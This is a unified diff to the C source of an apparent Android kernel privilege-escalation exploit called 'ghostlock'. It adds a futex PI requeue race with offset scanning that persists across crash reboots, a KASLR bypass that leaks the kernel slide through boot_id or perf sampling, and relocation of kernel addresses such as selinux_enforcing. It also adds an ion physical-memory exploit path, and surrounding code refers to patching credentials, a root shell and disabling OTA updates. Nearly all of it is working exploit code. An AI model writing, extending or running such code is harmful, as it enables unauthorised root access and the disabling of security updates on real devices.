@@ -38,6 +38,7 @@
 #include "gl_log.h"
 #include "gl_profile.h"
 #include "gl_shell.h"
+#include "gl_slide.h"
 
 #ifdef GL_STATIC_LIBC
 __asm__(".section .tbss,\"awT\",%nobits\n.balign 64\n.previous");
@@ -57,6 +58,10 @@ static struct gl_profile g_profile;
 #define TSK_PI_ZERO_HI (g_profile.task_pi_zero_end_off)
 #define TSK_PI_ANCHOR (g_profile.task_pi_blocked_off)
 #define PROFILE_THUMB (g_profile.thumb)
+#define MM_OBJS (g_profile.mm_objs)
+#define MM_SLAB_SHIFT (g_profile.mm_slab_shift)
+#define MM_SLAB_SIZE (1u << (g_profile.mm_slab_shift))
+#define MM_HARDCODE (g_profile.mm_hardcode)
 #define ASHMEM_FOPS (g_profile.ashmem_fops)
 #define ASHMEM_MISC_FOPS (g_profile.ashmem_misc_fops)
 #define ASHMEM_OPEN (g_profile.ashmem_open)
@@ -92,14 +97,16 @@ static struct gl_profile g_profile;
 #define KRW_WINDOW_MAX 0x60u
 #define FOPS_WINDOW 0x20u
 
+static uint64_t g_leak_anchor;
+static uint64_t g_leak_slide;
 static uint32_t f_wait, f_pi_target, f_pi_chain;
 static atomic_int waiter_tid, waiter_ready, waiter_waiting, owner_started;
 static atomic_int consumer_go, consumer_done, consumer_launch;
 #if STAMP_SWEEP_METHODS
 static atomic_long g_wrq_rc;
 static atomic_int g_wrq_errno, g_wrq_done;
-static atomic_int stamp_fresh;
 #endif
+static atomic_int stamp_fresh;
 static uint8_t stamp_buf[STAMP_LEN];
 #if STAMP_COMPAT
 static uint8_t stamp_user[STAMP_USER_LEN];
@@ -144,6 +151,16 @@ static const struct stamp_method stamp_methods[] = {
 #define STAMP_METHODS (sizeof(stamp_methods) / sizeof(stamp_methods[0]))
 #endif
 
+#if !STAMP_SWEEP_METHODS
+static unsigned g_stamp_cursor;
+static int g_stamp_pin = -1;
+static unsigned g_stamp_pin_boots;
+static int g_stamp_sync;
+static int g_stamp_fast;
+static unsigned g_stamp_step = STAMP_STEP;
+static unsigned g_stamp_pin_budget = STAMP_PIN_BOOTS;
+#endif
+
 struct local_sched_attr {
     uint32_t size, policy;
     uint64_t flags;
@@ -173,10 +190,101 @@ static long set_nice(int tid, int nice) {
 }
 
 #if !STAMP_SWEEP_METHODS
+static const char *stamp_state_path(void) {
+    const char *env = getenv("GHOSTLOCK_STATE");
+    if (env && *env)
+        return env;
+    return "/data/local/tmp/.ghostlock_stamp_arm32";
+}
+
+static void stamp_state_save(void) {
+    char line[96];
+    int n = snprintf(line, sizeof(line), "gla2 %d %u %d %u\n", g_stamp_offset, g_stamp_cursor,
+                     g_stamp_pin, g_stamp_pin_boots);
+    if (n <= 0)
+        return;
+    int fd = open(stamp_state_path(), O_WRONLY | O_CREAT | O_TRUNC, 0600);
+    if (fd < 0)
+        return;
+    if (write(fd, line, (size_t)n) == n)
+        fsync(fd);
+    close(fd);
+}
+
+static void stamp_state_load(void) {
+    char line[96];
+    int fd = open(stamp_state_path(), O_RDONLY);
+    if (fd < 0)
+        return;
+    ssize_t got = read(fd, line, sizeof(line) - 1);
+    close(fd);
+    if (got <= 0)
+        return;
+    line[got] = 0;
+    int offset = -1;
+    unsigned cursor = 0;
+    int pin = -1;
+    unsigned pin_boots = 0;
+    if (sscanf(line, "gla2 %d %u %d %u", &offset, &cursor, &pin, &pin_boots) == 4) {
+        if (offset >= 0 && offset + (int)STAMP_WAITER_LEN <= (int)STAMP_LEN)
+            g_stamp_offset = offset;
+        if (cursor + STAMP_WAITER_LEN <= STAMP_LEN)
+            g_stamp_cursor = cursor;
+        if (pin >= 0 && pin + (int)STAMP_WAITER_LEN <= (int)STAMP_LEN) {
+            g_stamp_pin = pin;
+            if (pin_boots <= STAMP_PIN_BOOTS)
+                g_stamp_pin_boots = pin_boots;
+        }
+    } else {
+        info("no usable stamp state, starting over");
+    }
+}
+
 static int prepare_stack_stamp(void) {
+    const char *env;
+    if (getenv("GHOSTLOCK_STAMP_RESET"))
+        unlink(stamp_state_path());
+    else
+        stamp_state_load();
+    if ((env = getenv("GHOSTLOCK_STAMP_OFFSET"))) {
+        int v = atoi(env);
+        g_stamp_offset = (v >= 0 && v + (int)STAMP_WAITER_LEN <= (int)STAMP_LEN) ? v : -1;
+        g_stamp_pin = -1;
+    }
+    if ((env = getenv("GHOSTLOCK_STAMP_SYNC")) && *env && *env != '0') {
+        g_stamp_sync = 1;
+        info("stamp handshake enabled, holding each stamp stable for the walk");
+    }
+    if ((env = getenv("GHOSTLOCK_STAMP_SWEEP_FAST")) && *env && *env != '0') {
+        g_stamp_fast = 1;
+        g_stamp_step = 8u;
+        g_stamp_pin_budget = 2u;
+        if ((env = getenv("GHOSTLOCK_STAMP_STEP"))) {
+            int v = atoi(env);
+            if (v >= (int)STAMP_STEP && (unsigned)v < STAMP_LEN)
+                g_stamp_step = (unsigned)v;
+        }
+        if ((env = getenv("GHOSTLOCK_STAMP_PINBOOTS"))) {
+            int v = atoi(env);
+            if (v >= 1 && v <= (int)STAMP_PIN_BOOTS)
+                g_stamp_pin_budget = (unsigned)v;
+        }
+        if (g_stamp_offset < 0 && g_stamp_pin < 0 && g_stamp_cursor == 0u &&
+            STAMP_OFFSET_HINT + STAMP_WAITER_LEN <= STAMP_LEN)
+            g_stamp_cursor = STAMP_OFFSET_HINT;
+        info("fast sweep enabled, step %u, abandoning a stuck offset after %u boots, from offset %u",
+             g_stamp_step, g_stamp_pin_budget, g_stamp_cursor);
+    }
     stamp_sock = socket(AF_INET6, SOCK_DGRAM, 0);
     if (stamp_sock < 0)
         return 0;
+    if (g_stamp_offset >= 0)
+        info("resuming at learned stamp offset %d", g_stamp_offset);
+    else if (g_stamp_pin >= 0)
+        info("resuming pinned stamp offset %d, boot %u of %u", g_stamp_pin,
+             g_stamp_pin_boots + 1u, g_stamp_pin_budget);
+    else if (g_stamp_cursor)
+        info("resuming scan at offset %u", g_stamp_cursor);
     return 1;
 }
 #else
@@ -319,6 +427,18 @@ static int prepare_stack_stamp(void) {
         int v = atoi(env);
         g_stamp_offset = (v >= 0 && v + (int)STAMP_WAITER_LEN <= (int)STAMP_LEN) ? v : -1;
     }
+    if (g_stamp_offset < 0 && g_profile.stamp_cursor &&
+        g_profile.stamp_cursor + STAMP_WAITER_LEN <= STAMP_LEN) {
+        g_stamp_cursor = g_profile.stamp_cursor;
+        g_stamp_resume = 0;
+    }
+    if (g_stamp_offset < 0 && (env = getenv("GHOSTLOCK_STAMP_CURSOR"))) {
+        int v = atoi(env);
+        if (v >= 0 && v + (int)STAMP_WAITER_LEN <= (int)STAMP_LEN) {
+            g_stamp_cursor = (unsigned)v;
+            g_stamp_resume = 0;
+        }
+    }
     unsigned first = g_stamp_validated >= 0 ? (unsigned)g_stamp_validated : g_stamp_attempted;
     for (unsigned i = first; i < STAMP_METHODS; i++) {
         const struct stamp_method *m = &stamp_methods[i];
@@ -380,8 +500,17 @@ static void stamp_stack(void) {
             __asm__ volatile("yield" ::: "memory");
     }
 #else
-    while (!atomic_load(&consumer_done))
-        setsockopt(stamp_sock, level, MCAST_JOIN_SOURCE_GROUP, stamp_buf, STAMP_LEN);
+    if (g_stamp_sync) {
+        while (!atomic_load(&consumer_done)) {
+            setsockopt(stamp_sock, level, MCAST_JOIN_SOURCE_GROUP, stamp_buf, STAMP_LEN);
+            atomic_store(&stamp_fresh, 1);
+            while (atomic_load(&stamp_fresh) && !atomic_load(&consumer_done))
+                __asm__ volatile("yield" ::: "memory");
+        }
+    } else {
+        while (!atomic_load(&consumer_done))
+            setsockopt(stamp_sock, level, MCAST_JOIN_SOURCE_GROUP, stamp_buf, STAMP_LEN);
+    }
 #endif
     for (;;)
         __asm__ volatile("yield" ::: "memory");
@@ -457,15 +586,42 @@ static int stamp_probe(int tid, unsigned off) {
     if (!atomic_load(&stamp_fresh))
         bad("probe %u got no fresh stamp", g_stamp_probes);
 #endif
+#if !STAMP_SWEEP_METHODS
+    if (g_stamp_sync && off < STAMP_LEN) {
+        atomic_store(&stamp_fresh, 0);
+        for (unsigned spin = 0; spin < STAMP_HANDSHAKE_SPINS; spin++) {
+            if (atomic_load(&stamp_fresh))
+                break;
+            __asm__ volatile("yield" ::: "memory");
+        }
+        if (!atomic_load(&stamp_fresh))
+            bad("probe %u got no fresh stamp", g_stamp_probes);
+    }
+#endif
     long ret = set_nice(tid, nice);
     usleep(CONSUMER_DELAY_US);
     g_stamp_probes++;
     if (ret)
         bad("stamp offset %u refused by sched_setattr, errno %d", off, errno);
-    int hit = find_fake_fops_word(STAMP_FOPS_WITNESS, ASHMEM_MISC_FOPS);
+    int hit;
+    if (g_leak_mode) {
+        uint64_t slide = gl_bootid_read_slide(g_leak_anchor);
+        if (slide != GL_SLIDE_BAD) {
+            g_leak_slide = slide;
+            hit = (int)off;
+        } else {
+            hit = -1;
+        }
+    } else {
+        hit = find_fake_fops_word(STAMP_FOPS_WITNESS, ASHMEM_MISC_FOPS);
+    }
     info("probe %u survived, witness %d", g_stamp_probes - 1, hit);
 #if STAMP_SWEEP_METHODS
     atomic_store(&stamp_fresh, 0);
+#endif
+#if !STAMP_SWEEP_METHODS
+    if (g_stamp_sync)
+        atomic_store(&stamp_fresh, 0);
 #endif
     return hit;
 }
@@ -550,26 +706,74 @@ static void *consumer_fn(void *unused) {
         stamp_state_save();
     }
 #else
+    if (g_stamp_fast && g_stamp_offset < 0 && g_stamp_pin >= 0 &&
+        g_stamp_pin_boots >= g_stamp_pin_budget) {
+        info("pinned offset %d stayed fatal for %u boots, stepping the scan past it",
+             g_stamp_pin, g_stamp_pin_boots);
+        g_stamp_cursor = (unsigned)g_stamp_pin + g_stamp_step;
+        if (g_stamp_cursor + STAMP_WAITER_LEN > STAMP_LEN)
+            g_stamp_cursor = 0;
+        g_stamp_pin = -1;
+        g_stamp_pin_boots = 0;
+        stamp_state_save();
+    }
     if (g_stamp_offset >= 0) {
-        g_stamp_hit = stamp_probe(tid, (unsigned)g_stamp_offset);
-    } else {
-        info("probing the stale waiter");
-        stamp_probe(tid, STAMP_LEN);
-        int hit = stamp_probe(tid, STAMP_OFFSET_HINT);
-        if (hit >= 0) {
-            g_stamp_offset = (int)STAMP_OFFSET_HINT;
-            g_stamp_hit = hit;
-        } else {
-            for (unsigned off = 0; off + STAMP_WAITER_LEN <= STAMP_LEN; off += STAMP_STEP) {
-                if (off == STAMP_OFFSET_HINT)
-                    continue;
-                hit = stamp_probe(tid, off);
-                if (hit >= 0) {
-                    g_stamp_offset = (int)off;
-                    g_stamp_hit = hit;
-                    break;
-                }
+        for (unsigned attempt = 0; attempt < STAMP_OFFSET_RETRIES; attempt++) {
+            g_stamp_hit = stamp_probe(tid, (unsigned)g_stamp_offset);
+            if (g_stamp_hit >= 0)
+                break;
+        }
+    } else if (g_stamp_pin >= 0) {
+        g_stamp_pin_boots++;
+        stamp_state_save();
+        info("retrying pinned stamp offset %d, boot %u of %u", g_stamp_pin, g_stamp_pin_boots,
+             g_stamp_pin_budget);
+        for (unsigned attempt = 0; attempt < STAMP_OFFSET_RETRIES; attempt++) {
+            int hit = stamp_probe(tid, (unsigned)g_stamp_pin);
+            if (hit >= 0) {
+                g_stamp_offset = g_stamp_pin;
+                g_stamp_hit = hit;
+                g_stamp_pin = -1;
+                g_stamp_pin_boots = 0;
+                stamp_state_save();
+                break;
             }
+        }
+        if (g_stamp_pin >= 0 && g_stamp_pin_boots >= g_stamp_pin_budget) {
+            info("pinned offset %d gave no hit, resuming the scan past it", g_stamp_pin);
+            g_stamp_cursor = (unsigned)g_stamp_pin + g_stamp_step;
+            g_stamp_pin = -1;
+            g_stamp_pin_boots = 0;
+            stamp_state_save();
+        }
+    } else {
+        info("scanning for the stale waiter from offset %u", g_stamp_cursor);
+        int hit = -1;
+        unsigned off = g_stamp_cursor;
+        while (off + STAMP_WAITER_LEN <= STAMP_LEN) {
+            g_stamp_cursor = off;
+            g_stamp_pin = (int)off;
+            g_stamp_pin_boots = 0;
+            stamp_state_save();
+            hit = stamp_probe(tid, off);
+            if (hit >= 0) {
+                g_stamp_offset = (int)off;
+                g_stamp_hit = hit;
+                g_stamp_pin = -1;
+                stamp_state_save();
+                break;
+            }
+            g_stamp_pin = -1;
+            off += g_stamp_step;
+            g_stamp_cursor = off;
+            stamp_state_save();
+        }
+        if (hit < 0 && off + STAMP_WAITER_LEN > STAMP_LEN) {
+            info("scanned the whole window with no panic, restarting the scan");
+            g_stamp_cursor = 0;
+            g_stamp_pin = -1;
+            g_stamp_pin_boots = 0;
+            stamp_state_save();
         }
     }
 #endif
@@ -807,6 +1011,13 @@ static void root_server(void) {
 }
 
 #include "gl_reclaim.h"
+
+#if GL_KERNEL64
+#include "gl_ion.h"
+#define GL_ION_AVAILABLE 1
+#else
+#define GL_ION_AVAILABLE 0
+#endif
 
 static void blob_word(uint8_t *blob, unsigned object_off, gl_word value) {
     memcpy(blob + object_off - ASHMEM_NAME_PREFIX_LEN, &value, sizeof(value));
@@ -1203,7 +1414,16 @@ static int patch_client_credentials(int client_fd, const char *comm) {
 }
 
 static int validate_loaded_profile(char *error, size_t error_size) {
-    if (strcmp(g_profile.exploit_path, "configfs-mm-reclaim-v1")) {
+    if (!strcmp(g_profile.exploit_path, "ion-phys-v1")) {
+        if (!GL_ION_AVAILABLE) {
+            snprintf(error, error_size, "ion-phys-v1 requires the arm64-kernel build");
+            return 0;
+        }
+        if (g_profile.kaslr) {
+            snprintf(error, error_size, "ion-phys-v1 requires exploit.kaslr=0");
+            return 0;
+        }
+    } else if (strcmp(g_profile.exploit_path, "configfs-mm-reclaim-v1")) {
         snprintf(error, error_size, "unsupported exploit path: %s", g_profile.exploit_path);
         return 0;
     }
@@ -1364,6 +1584,116 @@ static void disable_ota(const struct gl_runtime *runtime) {
         bad("ota partly disabled, %u of %u commands applied", applied, count);
 }
 
+static uint64_t leak_bootid_slide(void) {
+    if (!g_profile.leak_sink || !g_profile.leak_value || !g_profile.leak_text_anchor ||
+        !g_profile.page_offset || g_profile.phys_load < g_profile.phys_offset) {
+        info("profile has no boot_id leak gadget, trying perf sampling");
+        return gl_leak_kaslr_slide(g_profile.kernel_image_base);
+    }
+    uint64_t value_alias = gl_dmap_alias(g_profile.page_offset, g_profile.kernel_image_base,
+                                         g_profile.phys_offset, g_profile.phys_load,
+                                         g_profile.leak_value);
+    uint64_t sink_alias = gl_dmap_alias(g_profile.page_offset, g_profile.kernel_image_base,
+                                        g_profile.phys_offset, g_profile.phys_load,
+                                        g_profile.leak_sink);
+    if (value_alias < GL_HEAP_LOW || value_alias >= GL_HEAP_HIGH || sink_alias < GL_HEAP_LOW ||
+        sink_alias >= GL_HEAP_HIGH) {
+        bad("boot_id leak aliases 0x%llx 0x%llx fall outside the linear map",
+            (unsigned long long)value_alias, (unsigned long long)sink_alias);
+        return GL_SLIDE_BAD;
+    }
+    g_leak_anchor = g_profile.leak_text_anchor;
+    info("boot_id leak writes loggers alias 0x%llx into boot_id data 0x%llx",
+         (unsigned long long)value_alias, (unsigned long long)sink_alias);
+
+    int pfd[2];
+    if (pipe(pfd)) {
+        bad("boot_id leak pipe failed, errno %d", errno);
+        return GL_SLIDE_BAD;
+    }
+    pid_t child = fork();
+    if (child < 0) {
+        bad("boot_id leak fork failed, errno %d", errno);
+        close(pfd[0]);
+        close(pfd[1]);
+        return GL_SLIDE_BAD;
+    }
+    if (child == 0) {
+        close(pfd[0]);
+        uint64_t slide = GL_SLIDE_BAD;
+        g_leak_mode = 1;
+        if (prepare_stack_stamp() && prepare_reclaimed_page()) {
+            make_reclaimed_leak_payload(value_alias, sink_alias);
+            stamp_fill(STAMP_LEN, STAMP_NICE_A);
+            pthread_t w, o, c;
+            pthread_create(&w, NULL, waiter_fn, NULL);
+            pthread_create(&o, NULL, owner_fn, NULL);
+            pthread_create(&c, NULL, consumer_fn, NULL);
+            while (!atomic_load(&waiter_waiting) || !atomic_load(&owner_started))
+                usleep(1000);
+            usleep(200000);
+            errno = 0;
+            syscall(__NR_futex, &f_wait, FUTEX_CMP_REQUEUE_PI, 1, (void *)1, &f_pi_target, 0);
+            unsigned waited = 0;
+            while (!atomic_load(&consumer_done) && waited < STAMP_WAIT_MS) {
+                usleep(1000);
+                waited++;
+            }
+            if (g_leak_slide)
+                slide = g_leak_slide;
+            else {
+                uint64_t late = gl_bootid_read_slide(g_leak_anchor);
+                if (late != GL_SLIDE_BAD)
+                    slide = late;
+            }
+        }
+        (void)!write(pfd[1], &slide, sizeof(slide));
+        _exit(0);
+    }
+    close(pfd[1]);
+    uint64_t slide = GL_SLIDE_BAD;
+    ssize_t got = read(pfd[0], &slide, sizeof(slide));
+    close(pfd[0]);
+    int status = 0;
+    while (waitpid(child, &status, 0) < 0 && errno == EINTR) {
+    }
+    if (got != (ssize_t)sizeof(slide))
+        return GL_SLIDE_BAD;
+    return slide;
+}
+
+static int relocate_profile_for_kaslr(void) {
+    if (!g_profile.kaslr)
+        return 1;
+    if (!g_profile.kernel_image_base) {
+        bad("kaslr profile has no kernel_image_base to anchor the slide");
+        return 0;
+    }
+    uint64_t slide = leak_bootid_slide();
+    if (slide == GL_SLIDE_BAD) {
+        bad("could not leak the kernel base, no boot_id gadget and perf sampling is blocked");
+        return 0;
+    }
+    if (slide == 0) {
+        info("kaslr slide is zero, kernel loaded at its link address");
+        return 1;
+    }
+    good("kaslr slide 0x%llx", (unsigned long long)slide);
+    g_profile.init_task += slide;
+    g_profile.pi_task += slide;
+    g_profile.ashmem_fops += slide;
+    g_profile.ashmem_misc_fops += slide;
+    g_profile.ashmem_open += slide;
+    g_profile.ashmem_release += slide;
+    g_profile.ashmem_ioctl += slide;
+    g_profile.ashmem_mmap += slide;
+    g_profile.configfs_read_file += slide;
+    g_profile.configfs_write_file += slide;
+    g_profile.selinux_enforcing += slide;
+    g_profile.kernel_image_base += slide;
+    return 1;
+}
+
 int main(int argc, char **argv) {
     if (argc >= 1 && gl_shell_invoked_as_su(argv[0]))
         return root_su(argc, argv);
@@ -1414,6 +1744,9 @@ int main(int argc, char **argv) {
         return 0;
     }
 
+    if (!relocate_profile_for_kaslr())
+        return 2;
+
     if (!prepare_stack_stamp()) {
 #if STAMP_SWEEP_METHODS
         if (!g_stamp_exhausted)
@@ -1422,6 +1755,14 @@ int main(int argc, char **argv) {
         return 2;
     }
 
+#if GL_ION_AVAILABLE
+    if (!strcmp(g_profile.exploit_path, "ion-phys-v1")) {
+        if (!gl_ion_prepare_page()) {
+            bad("cannot prepare the ion carrier page");
+            return 2;
+        }
+    } else
+#endif
     if (!prepare_reclaimed_page()) {
         bad("cannot prepare a writable kernel page");
         return 2;
